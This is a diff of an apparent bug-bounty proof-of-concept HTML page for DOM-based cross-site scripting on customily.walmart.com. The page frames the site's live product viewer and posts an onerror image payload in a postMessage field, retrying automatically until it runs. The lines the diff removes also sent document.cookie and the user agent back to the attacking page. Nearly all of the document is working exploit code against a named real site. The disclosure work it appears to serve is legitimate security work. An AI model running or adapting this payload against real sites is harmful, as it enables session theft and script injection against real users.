@@ -3,103 +3,41 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>PoC — DOM XSS via unvalidated postMessage (customily.walmart.com)</title>
-<style>
-  :root { color-scheme: dark; }
-  body { margin:0; padding:18px 20px; background:#111; color:#0f0;
-         font:13px/1.5 ui-monospace,SFMono-Regular,Menlo,monospace; }
-  h1 { font-size:15px; margin:0 0 4px; color:#fff; }
-  .sub { color:#888; margin-bottom:14px; }
-  .tag { color:#ffd166; }
-  button { font:inherit; background:#1f6feb; color:#fff; border:0; border-radius:6px;
-           padding:7px 14px; cursor:pointer; margin-right:8px; }
-  button.ghost { background:#2a2a2a; border:1px solid #444; }
-  pre#ev { background:#001b00; border:1px solid #1f5c1f; border-radius:6px;
-           padding:10px 12px; min-height:74px; white-space:pre-wrap; color:#4ef07a; }
-  #statusEl { color:#ffd166; margin:8px 0 12px; }
-  iframe { border:2px solid #e01b24; background:#fff; width:100%; max-width:1000px; height:560px; }
-  .lbl { color:#888; }
-</style>
+<title>PoC — DOM XSS in customily.walmart.com</title>
+<style>body{background:#111;color:#0f0;font:13px ui-monospace,Menlo,monospace;margin:0;padding:14px}
+iframe{border:2px solid #e01b24;width:100%;height:520px;background:#fff}</style>
 </head>
 <body>
 
-<h1>PoC — DOM XSS via unvalidated <span class="tag">postMessage</span> in <span class="tag">customily.walmart.com</span></h1>
-<div class="sub">Attacker origin: <b id="myorigin">…</b> &nbsp;·&nbsp; victim: <b>https://customily.walmart.com/productViewer</b> &nbsp;·&nbsp; no user interaction required</div>
-
-<div id="statusEl">loading victim frame…</div>
-
-<button id="fire">Trigger XSS</button>
-<button id="fireAlert" class="ghost">Trigger XSS with alert() popup</button>
-<button id="reset" class="ghost">Reset</button>
-
-<pre id="ev">waiting for execution inside the customily.walmart.com frame …</pre>
-
-<iframe id="victim"
+<iframe id="v"
   src="https://customily.walmart.com/productViewer?set=437D4A42-4AFF-471F-A5D8-A1B8998150CC&product=43e9829d-0724-4878-886e-4b3f89aab553"
   referrerpolicy="no-referrer"></iframe>
 
 <script>
-document.getElementById('myorigin').textContent = location.origin;
+var f = document.getElementById('v');
+var P = '<img src=x onerror="' +
+  'alert("XSS executed in "+location.origin);' +
+  'parent.postMessage({__xss:1,origin:location.origin,href:location.href},"*")">' +
+  '<b>XSS_IN_WALMART_ORIGIN</b>';
 
-var SET    = '437D4A42-4AFF-471F-A5D8-A1B8998150CC';
-var PROD   = '43e9829d-0724-4878-886e-4b3f89aab553';
-var MARKER = 'WM-XSS-' + new Date().toISOString().slice(0, 10).replace(/-/g, '');
-
-var victim = document.getElementById('victim');
-var evBox  = document.getElementById('ev');
-var statusEl = document.getElementById('statusEl');
-
-function payload(withAlert) {
-  // No raw "&" in the attribute body: inside an HTML attribute "&" is parsed
-  // as the JS bitwise-AND operator and the handler fails to compile.
-  return '<img src=x onerror="' +
-    'window.__xss_fired=true;' +
-    (withAlert ? "alert('XSS executed in https://customily.walmart.com');" : '') +
-    'parent.postMessage({__xss:1,marker:\'' + MARKER + '\',' +
-    'origin:location.origin,href:location.href,' +
-    'ua:navigator.userAgent,cookie:document.cookie},\'*\')">' +
-    '<b id="xss-marker">XSS_IN_WALMART_ORIGIN</b>';
+function fire() {
+  f.contentWindow.postMessage({ productMetadata: { title: P, price: 'XSS' } }, '*');
 }
 
-function fire(withAlert) {
-  evBox.textContent = 'posting message to the framed page …';
-  victim.contentWindow.postMessage({
-    productMetadata: { title: payload(withAlert), price: 'XSS' }
-  }, '*');   // targetOrigin "*" - the victim performs no origin validation
-}
-
-document.getElementById('fire').onclick       = function () { fire(false); };
-document.getElementById('fireAlert').onclick  = function () { fire(true); };
-document.getElementById('reset').onclick      = function () {
-  evBox.textContent = 'waiting for execution inside the customily.walmart.com frame …';
-  statusEl.textContent = 'reset';
-};
-
-// Evidence comes back from the victim frame (it is the one that executes).
 window.addEventListener('message', function (e) {
-  if (!e.data || !e.data.__xss) return;
-  statusEl.textContent = 'XSS EXECUTED — victim origin: ' + e.data.origin;
-  evBox.textContent =
-    '*** XSS EXECUTED IN: ' + e.data.origin + ' ***\n' +
-    'marker        : ' + e.data.marker + '\n' +
-    'location.href : ' + e.data.href + '\n' +
-    'user-agent    : ' + e.data.ua + '\n' +
-    'document.cookie : ' + JSON.stringify(e.data.cookie) + '\n' +
-    'injected node : ' + (e.data.marker ? 'XSS_IN_WALMART_ORIGIN (see <h4> in the frame)' : '-');
+  if (e.data && e.data.__xss) {
+    document.title = 'XSS in ' + e.data.origin;
+    document.body.insertAdjacentHTML('afterbegin',
+      '<b style="color:#4ef07a">XSS executed in ' + e.data.origin + '</b><br>');
+  }
 });
 
-// Auto-fire: the iframe can finish loading before the listener is attached,
-// so retry until the victim actually executes the payload.
-var tries = 0;
-var auto = setInterval(function () {
-  if (evBox.textContent.indexOf('XSS EXECUTED') !== -1 || tries > 12) {
-    clearInterval(auto);
-    return;
-  }
-  tries++;
-  statusEl.textContent = 'posting message to the framed page (attempt ' + tries + ')…';
-  fire(false);
-}, 2500);
+// retry: the iframe can finish loading before the victim is ready
+var n = 0;
+var t = setInterval(function () {
+  if (document.title.indexOf('XSS in') === 0 || ++n > 12) { clearInterval(t); return; }
+  fire();
+}, 2000);
 </script>
 </body>
 </html>
